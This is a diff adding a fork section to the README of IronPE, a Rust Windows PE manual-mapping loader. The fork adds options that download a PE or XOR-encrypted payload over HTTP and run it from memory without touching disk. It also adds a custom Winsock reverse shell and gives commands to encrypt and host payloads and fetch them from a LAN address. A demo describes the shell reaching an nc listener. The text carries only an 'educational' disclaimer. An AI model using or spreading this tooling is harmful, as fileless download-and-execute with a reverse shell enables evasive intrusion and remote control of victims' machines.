@@ -1,3 +1,43 @@
+# IronPE — fork: remote fetching (`--remote`, `--remote-enc`)
+
+**Credits:** the manual-mapping loader in this repo is entirely the work of the original author, [**ISSAC (iss4cf0ng)**](https://github.com/iss4cf0ng/IronPE) (MIT license, kept intact below). This fork only extends it. Fork maintained by [@Knowntonone](https://github.com/Knowntonone).
+
+## What this fork adds
+
+- `--remote <url>` — fetch a PE over HTTP(S) and manual-map it directly from memory (no disk touch)
+- `--remote-enc <url> <key_hex>` — same, with single-byte XOR-encrypted payloads (pairs with `custom_revshell/encrypt.py`)
+- x86/x64 architecture auto-detection from the PE header before choosing a loader
+- `custom_revshell/` — minimal custom Winsock reverse shell in C, used as the manual-mapping test payload
+- Icon embedding via `build.rs` + `winres`
+
+## Usage (fork additions)
+
+```text
+IronPE.exe --remote http://192.168.1.10:8080/payload.exe
+IronPE.exe --remote-enc http://192.168.1.10:8080/payload.enc 77
+```
+
+Host an encrypted payload:
+
+```bash
+python custom_revshell/encrypt.py payload.exe payload.enc 77
+python -m http.server 8080
+```
+
+## Demo (fork additions)
+
+`--remote` mapping a payload straight from HTTP into memory while the custom Winsock revshell lands on the Kali `nc` listener:
+
+![Remote fetch](assets/remote_fetch_revshell.png)
+
+Interactive shell on the target — the payload never touched disk:
+
+![Mapped shell](assets/mapped_shell_filesystem.png)
+
+**For educational/research purposes only, in authorized lab environments.**
+
+---
+
 # IronPE - Minimal Windows PE manual loader written in Rust.
 
 Rust PE Loader / Manual Mapping Implementation
